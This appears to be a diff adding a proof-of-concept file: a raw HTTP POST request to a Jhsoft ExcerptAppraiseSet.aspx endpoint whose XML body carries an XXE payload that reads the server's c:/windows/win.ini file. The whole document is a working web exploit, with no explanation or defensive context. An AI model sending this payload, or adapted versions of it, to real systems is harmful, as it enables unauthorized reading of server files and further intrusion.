@@ -1,0 +1,14 @@
+POST /c6/Jhsoft.Web.Appraise/ExcerptAppraiseSet.aspx/ HTTP/1.1
+Host: 
+Accept: */*
+Accept-Encoding: gzip, deflate, br, zstd
+Connection: keep-alive
+Content-Length: 127
+Content-Type: application/xml
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36
+
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE root [
+<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">
+]>
+<root>&xxe;</root>
